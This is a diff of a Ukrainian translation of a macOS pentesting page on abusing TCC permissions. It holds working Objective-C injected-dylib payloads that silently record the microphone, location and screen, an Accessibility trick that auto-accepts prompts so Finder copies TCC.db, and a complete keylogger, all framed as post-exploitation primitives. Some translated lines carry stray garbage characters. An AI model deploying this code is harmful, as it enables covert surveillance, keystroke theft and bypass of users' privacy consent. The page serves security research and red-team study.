+        NSLog(@"[-] Access to microphone denied.");
+        return NO;
+    }
 }
 @end
 __attribute__((constructor))
 static void telegram(int argc, const char **argv) {
-[MicrophoneAccessChecker hasMicrophoneAccess];
+    [MicrophoneAccessChecker hasMicrophoneAccess];
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="ObjectiveC - Prompt"}}
-Викликати запит дозволу на використання мікрофона, якщо для поточного процесу все ще встановлено значення `NotDetermined`.<sup>[[3]](#references)</sup>
+Викликати запит на доступ до мікрофона, якщо для поточного процесу все ще встановлено значення `NotDetermined`.<sup>[[3]](#references)</sup>
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
 #import <dispatch/dispatch.h>
 __attribute__((constructor))
 static void micprompt(int argc, const char **argv) {
-if ([AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeAudio] != AVAuthorizationStatusNotDetermined) return;
-dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-[AVCaptureDevice requestAccessForMediaType:AVMediaTypeAudio completionHandler:^(BOOL granted) {
-NSLog(@"Microphone prompt result: %@", granted ? @"granted" : @"denied");
-dispatch_semaphore_signal(sem);
-}];
-dispatch_semaphore_wait(sem, DISPATCH_TIME_FOREVER);
+    if ([AVCaptureDevice authorizationStatusForMediaType:AVMediaTypeAudio] != AVAuthorizationStatusNotDetermined) return;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    [AVCaptureDevice requestAccessForMediaType:AVMediaTypeAudio completionHandler:^(BOOL granted) {
+        NSLog(@"Microphone prompt result: %@", granted ? @"granted" : @"denied");
+        dispatch_semaphore_signal(sem);
+    }];
+    dispatch_semaphore_wait(sem, DISPATCH_TIME_FOREVER);
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
-Запишіть 5-секундний аудіозапис і збережіть його в `/tmp/recording.wav`
+Запишіть 5-секундний аудіозапис і збережіть його в `/tmp/recording.wav`】【。
+
 ```bash
 # Check the microphones
 ffmpeg -f avfoundation -list_devices true -i ""
 # Use microphone from index 1 from the previous list to record
 ffmpeg -f avfoundation -i ":1" -t 5 /tmp/recording.wav
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-### System Audio (Core Audio process taps)
+### <span class="translation-source-anchor" id="system-audio-core-audio-process-taps"></span>Системне аудіо (відводи процесів Core Audio)
 
-- **Entitlement**: No dedicated system-audio-capture entitlement for an unsandboxed client (normal sandbox restrictions still apply)
-- **Usage description**: `NSAudioCaptureUsageDescription`
-- **TCC**: System Audio Recording (independent from the Microphone grant)
+- **Право**: Немає спеціального права на захоплення системного аудіо для клієнта без ізольованого середовища (звичайні обмеження ізольованого середовища все одно діють)
+- **Опис використання**: `NSAudioCaptureUsageDescription`
+- **TCC**: Запис системного аудіо (незалежний від дозволу на використання мікрофона)
 
-On **macOS 14.2+**, Core Audio process taps can copy the outgoing audio of selected processes, a group of processes, or the global mix without installing a virtual loopback driver. The low-level chain is `CATapDescription` -> `AudioHardwareCreateProcessTap` -> private aggregate device -> `AudioDeviceIOProc`; the first attempt to start recording through an aggregate containing the tap causes macOS to request System Audio Recording access. A bundle must contain `NSAudioCaptureUsageDescription` or the consent flow cannot work correctly.<sup>[[7]](#references)</sup>
+У **macOS 14.2+** відводи процесів Core Audio можуть копіювати вихідне аудіо вибраних процесів, групи процесів або загального міксу без встановлення віртуального драйвера петлі зворотного зв’язку. Низькорівневий ланцюжок такий: `CATapDescription` -> `AudioHardwareCreateProcessTap` -> приватний агрегатний пристрій -> `AudioDeviceIOProc`; перша спроба почати запис через агрегат, що містить відвід, змушує macOS запросити доступ до запису системного аудіо. Пакет має містити `NSAudioCaptureUsageDescription`, інакше процес надання згоди не працюватиме належним чином.<sup>[[7]](#references)</sup>
 
-For a fast payload, [`catap`](https://github.com/sbetko/catap) wraps the tap, aggregate-device, IO callback, WAV writer, and cleanup lifecycle:<sup>[[8]](#references)</sup>
+Для швидкого пейлоада [`catap`](https://github.com/sbetko/catap) об’єднує відвід, агрегатний пристрій, зворотний виклик IO, записувач WAV і життєвий цикл очищення:<sup>[[8]](#references)</sup>
+
 ```bash
 python3 -m venv /tmp/catap-env
 source /tmp/catap-env/bin/activate
@@ -645,20 +688,22 @@ catap list-apps
 catap record Safari -d 10 -o /tmp/safari.wav
 catap record --system -d 10 -o /tmp/system-mix.wav
 ```
-> [!WARNING]
-> TCC прив’язує CLI capture до **термінальної програми-хоста**, а не лише до процесу Python. Без дозволу System Audio Recording графік Core Audio може запускатися й передавати буфери правильного розміру, але **заповнені нулями**, що легко помилково сприйняти як робочий capture тихої цілі. Надайте дозвіл хосту, перезапустіть його та повторіть із завідомо чутним джерелом; `catap` також повідомляє, коли запис містив лише тишу.<sup>[[8]](#references)</sup>
 
-### Розташування
+> [!WARNING]
+> TCC пов’язує захоплення аудіо з CLI із **застосунком термінала, у якому він працює**, а не лише з процесом Python. Без дозволу на запис системного аудіо граф Core Audio може запуститися й передавати буфери правильного розміру, але **заповнені нулями** — це легко помилково сприйняти як успішний запис тихого джерела. Надайте дозвіл застосунку-хосту, перезапустіть його й повторіть перевірку з джерелом, про яке відомо, що воно відтворює звук; `catap` також повідомляє, якщо запис містив лише тишу.<sup>[[8]](#references)</sup>
+
+### <span class="translation-source-anchor" id="розташування"></span><span class="translation-source-anchor" id="location"></span>Місцезнаходження
 
 > [!TIP]
-> Щоб програма отримала доступ до розташування, **Location Services** (у розділі Privacy & Security) **має бути увімкнено**. Інакше програма не зможе отримати до нього доступ.
+> Щоб застосунок отримав доступ до місцезнаходження, **Служби геолокації** (у розділі «Приватність і безпека») **мають бути ввімкнені**; інакше він не зможе отримати до нього доступ.
 
-- **Entitlement**: `com.apple.security.personal-information.location`
-- **TCC**: Надається у `/var/db/locationd/clients.plist`
+- **Право доступу**: `com.apple.security.personal-information.location`
+- **TCC**: Надано у `/var/db/locationd/clients.plist`
 
 {{#tabs}}
 {{#tab name="ObjectiveC"}}
-Запишіть розташування у `/tmp/logs.txt`
+Запишіть місцезнаходження у `/tmp/logs.txt`
+
 ```objectivec
 #include <syslog.h>
 #include <stdio.h>
@@ -671,14 +716,14 @@ catap record --system -d 10 -o /tmp/system-mix.wav
 @implementation LocationManagerDelegate
 
 - (void)locationManager:(CLLocationManager *)manager didUpdateLocations:(NSArray<CLLocation *> *)locations {
-CLLocation *location = [locations lastObject];
-NSLog(@"Current location: %@", location);
-exit(0); // Exit the program after receiving the first location update
+    CLLocation *location = [locations lastObject];
+    NSLog(@"Current location: %@", location);
+    exit(0); // Exit the program after receiving the first location update
 }
 
 - (void)locationManager:(CLLocationManager *)manager didFailWithError:(NSError *)error {
-NSLog(@"Error getting location: %@", error);
-exit(1); // Exit the program on error
+    NSLog(@"Error getting location: %@", error);
+    exit(1); // Exit the program on error
 }
 
 @end
@@ -686,29 +731,31 @@ exit(1); // Exit the program on error
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
-NSLog(@"Getting location");
-CLLocationManager *locationManager = [[CLLocationManager alloc] init];
-LocationManagerDelegate *delegate = [[LocationManagerDelegate alloc] init];
-locationManager.delegate = delegate;
+    NSLog(@"Getting location");
+    CLLocationManager *locationManager = [[CLLocationManager alloc] init];
+    LocationManagerDelegate *delegate = [[LocationManagerDelegate alloc] init];
+    locationManager.delegate = delegate;
 
-[locationManager requestWhenInUseAuthorization]; // or use requestAlwaysAuthorization
-[locationManager startUpdatingLocation];
+    [locationManager requestWhenInUseAuthorization]; // or use requestAlwaysAuthorization
+    [locationManager startUpdatingLocation];
 
-NSRunLoop *runLoop = [NSRunLoop currentRunLoop];
-while (true) {
-[runLoop runUntilDate:[NSDate dateWithTimeIntervalSinceNow:1.0]];
-}
+    NSRunLoop *runLoop = [NSRunLoop currentRunLoop];
+    while (true) {
+        [runLoop runUntilDate:[NSDate dateWithTimeIntervalSinceNow:1.0]];
+    }
 
-NSLog(@"Location completed successfully.");
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    NSLog(@"Location completed successfully.");
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
-Отримати поточне розташування з shell.<sup>[[2]](#references)</sup>
+Отримайте поточне розташування з оболонки.<sup>[[2]](#references)</sup>
+
 ```bash
 # Fast option: use a dedicated CoreLocation CLI helper
 brew install --cask corelocationcli
@@ -717,20 +764,22 @@ CoreLocationCLI --json
 # Keep printing updates while the device moves
 CoreLocationCLI --watch --format '%latitude %longitude %speed %time'
 ```
+
 > [!TIP]
-> Це все ще залежить від увімкнених **Location Services** і надання інструменту / терміналу дозволу TCC. `CoreLocationCLI` також покладається на позиціонування за допомогою Wi-Fi на більшості Mac, тому вимкнення Wi-Fi часто призводить до `kCLErrorDomain error 0`.
+> Це все ще залежить від того, чи ввімкнено **Служби геолокації** та чи отримав інструмент / термінал схвалення TCC. `CoreLocationCLI` також покладається на позиціювання за допомогою Wi-Fi на більшості комп’ютерів Mac, тому вимкнений Wi-Fi часто призводить до `kCLErrorDomain error 0`.
 
 {{#endtab}}
 {{#endtabs}}
 
-### Запис екрана
+### <span class="translation-source-anchor" id="screen-recording"></span>Запис екрана
 
-- **Entitlement**: None
+- **Право**: Жодне
 - **TCC**: `kTCCServiceScreenCapture`
 
 {{#tabs}}
 {{#tab name="ObjectiveC"}}
 Записати головний екран протягом 5 с у `/tmp/screen.mov`
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <AVFoundation/AVFoundation.h>
@@ -743,15 +792,15 @@ CoreLocationCLI --watch --format '%latitude %longitude %speed %time'
 @implementation MyRecordingDelegate
 
 - (void)captureOutput:(AVCaptureFileOutput *)output
-didFinishRecordingToOutputFileAtURL:(NSURL *)outputFileURL
-fromConnections:(NSArray *)connections
-error:(NSError *)error {
-if (error) {
-NSLog(@"Recording error: %@", error);
-} else {
-NSLog(@"Recording finished successfully.");
-}
-exit(0);
+    didFinishRecordingToOutputFileAtURL:(NSURL *)outputFileURL
+    fromConnections:(NSArray *)connections
+    error:(NSError *)error {
+    if (error) {
+        NSLog(@"Recording error: %@", error);
+    } else {
+        NSLog(@"Recording finished successfully.");
+    }
+    exit(0);
 }
 
 @end
@@ -759,36 +808,38 @@ exit(0);
 __attribute__((constructor))
 void myconstructor(int argc, const char **argv)
 {
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
-AVCaptureSession *captureSession = [[AVCaptureSession alloc] init];
-AVCaptureScreenInput *screenInput = [[AVCaptureScreenInput alloc] initWithDisplayID:CGMainDisplayID()];
-if ([captureSession canAddInput:screenInput]) {
-[captureSession addInput:screenInput];
-}
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    AVCaptureSession *captureSession = [[AVCaptureSession alloc] init];
+    AVCaptureScreenInput *screenInput = [[AVCaptureScreenInput alloc] initWithDisplayID:CGMainDisplayID()];
+    if ([captureSession canAddInput:screenInput]) {
+        [captureSession addInput:screenInput];
+    }
 
-AVCaptureMovieFileOutput *fileOutput = [[AVCaptureMovieFileOutput alloc] init];
-if ([captureSession canAddOutput:fileOutput]) {
-[captureSession addOutput:fileOutput];
-}
+    AVCaptureMovieFileOutput *fileOutput = [[AVCaptureMovieFileOutput alloc] init];
+    if ([captureSession canAddOutput:fileOutput]) {
+        [captureSession addOutput:fileOutput];
+    }
 
-[captureSession startRunning];
+    [captureSession startRunning];
 
-MyRecordingDelegate *delegate = [[MyRecordingDelegate alloc] init];
-[fileOutput startRecordingToOutputFileURL:[NSURL fileURLWithPath:@"/tmp/screen.mov"] recordingDelegate:delegate];
+    MyRecordingDelegate *delegate = [[MyRecordingDelegate alloc] init];
+    [fileOutput startRecordingToOutputFileURL:[NSURL fileURLWithPath:@"/tmp/screen.mov"] recordingDelegate:delegate];
 
-// Run the loop for 5 seconds to capture
-dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(5 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
-[fileOutput stopRecording];
-});
+    // Run the loop for 5 seconds to capture
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(5 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+        [fileOutput stopRecording];
+    });
 
-CFRunLoopRun();
-freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
+    CFRunLoopRun();
+    freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="ObjectiveC - Check / Prompt"}}
-Перевіряє, чи може поточний процес захоплювати екран, і за потреби викликає запит TCC.
+Перевірте, чи може поточний процес знімати екран і, за потреби, викликати запит TCC.
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <CoreGraphics/CoreGraphics.h>
@@ -797,37 +848,41 @@ freopen("/tmp/logs.txt", "w", stderr); // Redirect stderr to /tmp/logs.txt
 
 __attribute__((constructor))
 static void screencheck(int argc, const char **argv) {
-freopen("/tmp/logs.txt", "a", stderr);
-BOOL allowed = CGPreflightScreenCaptureAccess();
-if (!allowed) {
-allowed = CGRequestScreenCaptureAccess();
-}
-NSLog(@"Screen capture access: %@", allowed ? @"granted" : @"denied");
-fclose(stderr);
+    freopen("/tmp/logs.txt", "a", stderr);
+    BOOL allowed = CGPreflightScreenCaptureAccess();
+    if (!allowed) {
+        allowed = CGRequestScreenCaptureAccess();
+    }
+    NSLog(@"Screen capture access: %@", allowed ? @"granted" : @"denied");
+    fclose(stderr);
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Shell"}}
-Записати головний екран протягом 5 с
+Записати головний екран протягом 5 с】【。
+
 ```bash
 screencapture -V 5 /tmp/screen.mov
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
 > [!TIP]
-> У **macOS 12.3+** `ScreenCaptureKit` зазвичай є кращим post-exploitation primitive, ніж `AVCaptureScreenInput`: він підтримує високопродуктивний стримінг, захоплення окремих кадрів за допомогою `SCScreenshotManager` і стримінг **системного аудіо**. Останні оновлення `ScreenCaptureKit` також додали `captureMicrophone` / `microphoneCaptureDeviceID` до `SCStreamConfiguration`, а також `SCRecordingOutput` для запису безпосередньо у файл, тож один hijacked screen-capture client може зберігати екран + системне аудіо безпосередньо та додавати аудіо з мікрофона, якщо процес також має `kTCCServiceMicrophone`.<sup>[[4]](#references)</sup> Інші primitive для зловживань desktop-session див. на [цій пов’язаній сторінці](../macos-input-monitoring-screen-capture-accessibility.md).
+> У **macOS 12.3+** `ScreenCaptureKit` зазвичай є кращим примітивом постексплуатації, ніж `AVCaptureScreenInput`: він підтримує високопродуктивну потокову передачу, захоплення окремих кадрів за допомогою `SCScreenshotManager` і потокову передачу **системного аудіо**. В останніх оновленнях `ScreenCaptureKit` також додано `captureMicrophone` / `microphoneCaptureDeviceID` у `SCStreamConfiguration`, а також `SCRecordingOutput` для безпосереднього запису у файл, тож один перехоплений клієнт захоплення екрана може напряму зберігати зображення з екрана й системне аудіо, а також додавати звук із мікрофона, якщо процес має і `kTCCServiceMicrophone`.<sup>[[4]](#references)</sup> Щоб дізнатися про інші примітиви зловживання сеансом робочого столу, перегляньте [цю пов’язану сторінку](../macos-input-monitoring-screen-capture-accessibility.md).
 
-### Accessibility
+### <span class="translation-source-anchor" id="accessibility"></span>Спеціальні можливості
 
-- **Entitlement**: None
+- **Entitlement**: Немає
 - **TCC**: `kTCCServiceAccessibility`
 
-Використайте TCC privilege, щоб дозволити Finder натискати Enter і таким чином обійти TCC
+Скористайтеся привілеєм TCC, щоб прийняти керування Finder, натиснувши Enter, і таким чином обійти TCC.
 
 {{#tabs}}
 {{#tab name="Accept TCC"}}
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <ApplicationServices/ApplicationServices.h>
@@ -837,65 +892,69 @@ screencapture -V 5 /tmp/screen.mov
 // TODO: Improve to monitor the foreground app and press enter when TCC appears
 
 void SimulateKeyPress(CGKeyCode keyCode) {
-CGEventRef keyDownEvent = CGEventCreateKeyboardEvent(NULL, keyCode, true);
-CGEventRef keyUpEvent = CGEventCreateKeyboardEvent(NULL, keyCode, false);
-CGEventPost(kCGHIDEventTap, keyDownEvent);
-CGEventPost(kCGHIDEventTap, keyUpEvent);
-if (keyDownEvent) CFRelease(keyDownEvent);
-if (keyUpEvent) CFRelease(keyUpEvent);
+    CGEventRef keyDownEvent = CGEventCreateKeyboardEvent(NULL, keyCode, true);
+    CGEventRef keyUpEvent = CGEventCreateKeyboardEvent(NULL, keyCode, false);
+    CGEventPost(kCGHIDEventTap, keyDownEvent);
+    CGEventPost(kCGHIDEventTap, keyUpEvent);
+    if (keyDownEvent) CFRelease(keyDownEvent);
+    if (keyUpEvent) CFRelease(keyUpEvent);
 }
 
 void RunAppleScript() {
-NSLog(@"Starting AppleScript");
-NSString *scriptSource = @"tell application \"Finder\"\n"
-"set sourceFile to POSIX file \"/Library/Application Support/com.apple.TCC/TCC.db\" as alias\n"
-"set targetFolder to POSIX file \"/tmp\" as alias\n"
-"duplicate file sourceFile to targetFolder with replacing\n"
-"end tell\n";
+    NSLog(@"Starting AppleScript");
+    NSString *scriptSource = @"tell application \"Finder\"\n"
+                             "set sourceFile to POSIX file \"/Library/Application Support/com.apple.TCC/TCC.db\" as alias\n"
+                             "set targetFolder to POSIX file \"/tmp\" as alias\n"
+                             "duplicate file sourceFile to targetFolder with replacing\n"
+                             "end tell\n";
 
-NSDictionary *errorDict = nil;
-NSAppleScript *appleScript = [[NSAppleScript alloc] initWithSource:scriptSource];
-[appleScript executeAndReturnError:&errorDict];
+    NSDictionary *errorDict = nil;
+    NSAppleScript *appleScript = [[NSAppleScript alloc] initWithSource:scriptSource];
+    [appleScript executeAndReturnError:&errorDict];
 
-if (errorDict) {
-NSLog(@"AppleScript Error: %@", errorDict);
-}
+    if (errorDict) {
+        NSLog(@"AppleScript Error: %@", errorDict);
+    }
 }
 
 int main() {
-@autoreleasepool {
-dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0), ^{
-RunAppleScript();
-});
+    @autoreleasepool {
+        dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0), ^{
+            RunAppleScript();
+        });
 
-// Simulate pressing the Enter key every 0.1 seconds
-NSLog(@"Starting key presses");
-for (int i = 0; i < 10; ++i) {
-SimulateKeyPress((CGKeyCode)36); // Key code for Enter
-usleep(100000); // 0.1 seconds
-}
-}
-return 0;
+        // Simulate pressing the Enter key every 0.1 seconds
+        NSLog(@"Starting key presses");
+        for (int i = 0; i < 10; ++i) {
+            SimulateKeyPress((CGKeyCode)36); // Key code for Enter
+            usleep(100000); // 0.1 seconds
+        }
+    }
+    return 0;
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Check / Prompt"}}
-Перевіряє, чи є поточний процес довіреним для Accessibility, і просить macOS показати інтерфейс надання згоди, якщо це не так.
+Перевірте, чи має поточний процес дозвіл на використання функції «Універсальний доступ», і попросіть macOS показати інтерфейс запиту згоди, якщо такого дозволу немає.
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <ApplicationServices/ApplicationServices.h>
 __attribute__((constructor))
 static void axprompt(int argc, const char **argv) {
-NSDictionary *opts = @{(__bridge id)kAXTrustedCheckOptionPrompt: @YES};
-BOOL trusted = AXIsProcessTrustedWithOptions((__bridge CFDictionaryRef)opts);
-NSLog(@"Accessibility access: %@", trusted ? @"granted" : @"pending/denied");
+    NSDictionary *opts = @{(__bridge id)kAXTrustedCheckOptionPrompt: @YES};
+    BOOL trusted = AXIsProcessTrustedWithOptions((__bridge CFDictionaryRef)opts);
+    NSLog(@"Accessibility access: %@", trusted ? @"granted" : @"pending/denied");
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="Keylogger"}}
-Зберігати натиснуті клавіші у **`/tmp/keystrokes.txt`**
+Зберігайте натиснуті клавіші у **`/tmp/keystrokes.txt`**、】【
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <ApplicationServices/ApplicationServices.h>
@@ -906,116 +965,117 @@ NSLog(@"Accessibility access: %@", trusted ? @"granted" : @"pending/denied");
 NSString *const kKeystrokesLogPath = @"/tmp/keystrokes.txt";
 
 void AppendStringToFile(NSString *str, NSString *filePath) {
-NSFileHandle *fileHandle = [NSFileHandle fileHandleForWritingAtPath:filePath];
-if (fileHandle) {
-[fileHandle seekToEndOfFile];
-[fileHandle writeData:[str dataUsingEncoding:NSUTF8StringEncoding]];
-[fileHandle closeFile];
-} else {
-// If the file does not exist, create it
-[str writeToFile:filePath atomically:YES encoding:NSUTF8StringEncoding error:nil];
-}
+    NSFileHandle *fileHandle = [NSFileHandle fileHandleForWritingAtPath:filePath];
+    if (fileHandle) {
+        [fileHandle seekToEndOfFile];
+        [fileHandle writeData:[str dataUsingEncoding:NSUTF8StringEncoding]];
+        [fileHandle closeFile];
+    } else {
+        // If the file does not exist, create it
+        [str writeToFile:filePath atomically:YES encoding:NSUTF8StringEncoding error:nil];
+    }
 }
 
 CGEventRef KeyboardEventCallback(CGEventTapProxy proxy, CGEventType type, CGEventRef event, void *refcon) {
-if (type == kCGEventKeyDown) {
-CGKeyCode keyCode = (CGKeyCode)CGEventGetIntegerValueField(event, kCGKeyboardEventKeycode);
+    if (type == kCGEventKeyDown) {
+        CGKeyCode keyCode = (CGKeyCode)CGEventGetIntegerValueField(event, kCGKeyboardEventKeycode);
 
-NSString *keyString = nil;
-// First, handle special non-printable keys
-switch (keyCode) {
-case kVK_Return: keyString = @"<Return>"; break;
-case kVK_Tab: keyString = @"<Tab>"; break;
-case kVK_Space: keyString = @"<Space>"; break;
-case kVK_Delete: keyString = @"<Delete>"; break;
-case kVK_Escape: keyString = @"<Escape>"; break;
-case kVK_Command: keyString = @"<Command>"; break;
-case kVK_Shift: keyString = @"<Shift>"; break;
-case kVK_CapsLock: keyString = @"<CapsLock>"; break;
-case kVK_Option: keyString = @"<Option>"; break;
-case kVK_Control: keyString = @"<Control>"; break;
-case kVK_RightControl: keyString = @"<Control>"; break;
-case kVK_RightShift: keyString = @"<Shift>"; break;
-case kVK_RightOption: keyString = @"<Option>"; break;
-case kVK_Function: keyString = @"<Function>"; break;
-case kVK_F1: keyString = @"<F1>"; break;
-case kVK_F2: keyString = @"<F2>"; break;
-case kVK_F3: keyString = @"<F3>"; break;
-// Add more cases here for other non-printable keys...
-default: break; // Not a special non-printable key
-}
+        NSString *keyString = nil;
+        // First, handle special non-printable keys
+        switch (keyCode) {
+            case kVK_Return: keyString = @"<Return>"; break;
+            case kVK_Tab: keyString = @"<Tab>"; break;
+            case kVK_Space: keyString = @"<Space>"; break;
+            case kVK_Delete: keyString = @"<Delete>"; break;
+            case kVK_Escape: keyString = @"<Escape>"; break;
+            case kVK_Command: keyString = @"<Command>"; break;
+            case kVK_Shift: keyString = @"<Shift>"; break;
+            case kVK_CapsLock: keyString = @"<CapsLock>"; break;
+            case kVK_Option: keyString = @"<Option>"; break;
+            case kVK_Control: keyString = @"<Control>"; break;
+            case kVK_RightControl: keyString = @"<Control>"; break;
+            case kVK_RightShift: keyString = @"<Shift>"; break;
+            case kVK_RightOption: keyString = @"<Option>"; break;
+            case kVK_Function: keyString = @"<Function>"; break;
+            case kVK_F1: keyString = @"<F1>"; break;
+            case kVK_F2: keyString = @"<F2>"; break;
+            case kVK_F3: keyString = @"<F3>"; break;
+            // Add more cases here for other non-printable keys...
+            default: break; // Not a special non-printable key
+        }
 
-// If it's not a special key, try to translate it
-if (!keyString) {
-UniCharCount maxStringLength = 4;
-UniCharCount actualStringLength = 0;
-UniChar unicodeString[maxStringLength];
+        // If it's not a special key, try to translate it
+        if (!keyString) {
+            UniCharCount maxStringLength = 4;
+            UniCharCount actualStringLength = 0;
+            UniChar unicodeString[maxStringLength];
 
-TISInputSourceRef currentKeyboard = TISCopyCurrentKeyboardInputSource();
-CFDataRef layoutData = TISGetInputSourceProperty(currentKeyboard, kTISPropertyUnicodeKeyLayoutData);
-const UCKeyboardLayout *keyboardLayout = (const UCKeyboardLayout *)CFDataGetBytePtr(layoutData);
+            TISInputSourceRef currentKeyboard = TISCopyCurrentKeyboardInputSource();
+            CFDataRef layoutData = TISGetInputSourceProperty(currentKeyboard, kTISPropertyUnicodeKeyLayoutData);
+            const UCKeyboardLayout *keyboardLayout = (const UCKeyboardLayout *)CFDataGetBytePtr(layoutData);
 
-UInt32 deadKeyState = 0;
-OSStatus status = UCKeyTranslate(keyboardLayout,
-keyCode,
-kUCKeyActionDown,
-0,
-LMGetKbdType(),
-kUCKeyTranslateNoDeadKeysBit,
-&deadKeyState,
-maxStringLength,
-&actualStringLength,
-unicodeString);
-CFRelease(currentKeyboard);
+            UInt32 deadKeyState = 0;
+            OSStatus status = UCKeyTranslate(keyboardLayout,
+                                             keyCode,
+                                             kUCKeyActionDown,
+                                             0,
+                                             LMGetKbdType(),
+                                             kUCKeyTranslateNoDeadKeysBit,
+                                             &deadKeyState,
+                                             maxStringLength,
+                                             &actualStringLength,
+                                             unicodeString);
+            CFRelease(currentKeyboard);
 
-if (status == noErr && actualStringLength > 0) {
-keyString = [NSString stringWithCharacters:unicodeString length:actualStringLength];
-} else {
-keyString = [NSString stringWithFormat:@"<KeyCode: %d>", keyCode];
-}
-}
+            if (status == noErr && actualStringLength > 0) {
+                keyString = [NSString stringWithCharacters:unicodeString length:actualStringLength];
+            } else {
+                keyString = [NSString stringWithFormat:@"<KeyCode: %d>", keyCode];
+            }
+        }
 
-NSString *logString = [NSString stringWithFormat:@"%@\n", keyString];
-AppendStringToFile(logString, kKeystrokesLogPath);
-}
-return event;
+        NSString *logString = [NSString stringWithFormat:@"%@\n", keyString];
+        AppendStringToFile(logString, kKeystrokesLogPath);
+    }
+    return event;
 }
 
 int main() {
-@autoreleasepool {
-CGEventMask eventMask = CGEventMaskBit(kCGEventKeyDown);
-CFMachPortRef eventTap = CGEventTapCreate(kCGSessionEventTap, kCGHeadInsertEventTap, 0, eventMask, KeyboardEventCallback, NULL);
+    @autoreleasepool {
+        CGEventMask eventMask = CGEventMaskBit(kCGEventKeyDown);
+        CFMachPortRef eventTap = CGEventTapCreate(kCGSessionEventTap, kCGHeadInsertEventTap, 0, eventMask, KeyboardEventCallback, NULL);
 
-if (!eventTap) {
-NSLog(@"Failed to create event tap");
-exit(1);
-}
+        if (!eventTap) {
+            NSLog(@"Failed to create event tap");
+            exit(1);
+        }
 
-CFRunLoopSourceRef runLoopSource = CFMachPortCreateRunLoopSource(kCFAllocatorDefault, eventTap, 0);
-CFRunLoopAddSource(CFRunLoopGetCurrent(), runLoopSource, kCFRunLoopCommonModes);
-CGEventTapEnable(eventTap, true);
-CFRunLoopRun();
-}
-return 0;
+        CFRunLoopSourceRef runLoopSource = CFMachPortCreateRunLoopSource(kCFAllocatorDefault, eventTap, 0);
+        CFRunLoopAddSource(CFRunLoopGetCurrent(), runLoopSource, kCFRunLoopCommonModes);
+        CGEventTapEnable(eventTap, true);
+        CFRunLoopRun();
+    }
+    return 0;
 }
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-> [!CAUTION] > **Дозвіл Accessibility є дуже потужним**, його можна зловживати й іншими способами, наприклад виконати **keystrokes attack** лише за його допомогою, без потреби викликати System Events.
+> [!CAUTION] > **Дозвіл на доступність — це дуже потужний дозвіл**: ним можна зловживати й в інші способи. Наприклад, його можна використовувати для **атаки з імітацією натискання клавіш**, не викликаючи System Events.
 
 > [!TIP]
-> Новіші версії macOS також розділяють зловживання desktop-сесією між **Input Monitoring** (`kTCCServiceListenEvent`) і **synthetic input** (`kTCCServicePostEvent`). Якщо вам потрібні keylogging, screen grabs або raw event injection замість автоматизації AXUIElement, перегляньте [macOS Input Monitoring, Screen Capture & Accessibility Abuse](../macos-input-monitoring-screen-capture-accessibility.md).
+> У новіших версіях macOS зловживання сеансом робочого столу також розділено між **моніторингом введення** (`kTCCServiceListenEvent`) і **синтетичним введенням** (`kTCCServicePostEvent`). Якщо вам потрібні перехоплення натискань клавіш, захоплення екрана або безпосереднє впровадження подій замість автоматизації AXUIElement, перегляньте статтю [Моніторинг введення, захоплення екрана та зловживання доступністю в macOS](../macos-input-monitoring-screen-capture-accessibility.md).
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [Cisco Talos - Як численні вразливості в Microsoft apps для macOS прокладають шлях до викрадення дозволів](https://blog.talosintelligence.com/how-multiple-vulnerabilities-in-microsoft-apps-for-macos-pave-the-way-to-stealing-permissions/)
+- [1] [Cisco Talos — Як кілька вразливостей у програмах Microsoft для macOS прокладають шлях до викрадення дозволів](https://blog.talosintelligence.com/how-multiple-vulnerabilities-in-microsoft-apps-for-macos-pave-the-way-to-stealing-permissions/)
 - [2] [CoreLocationCLI](https://github.com/fulldecent/corelocationcli)
-- [3] [Apple Developer - Запит авторизації для захоплення медіа в macOS](https://developer.apple.com/documentation/bundleresources/requesting-authorization-for-media-capture-on-macos?language=objc)
-- [4] [Apple Developer - Захоплення HDR-вмісту за допомогою ScreenCaptureKit (WWDC24)](https://developer.apple.com/videos/play/wwdc2024/10088/)
-- [5] [vsociety - CVE-2023-26818: Обхід macOS TCC за допомогою Telegram із використанням DyLib Injection, частина 1](https://vsociety.medium.com/cve-2023-26818-macos-tcc-bypass-with-telegram-using-dylib-injection-part1-768b34efd8c4)
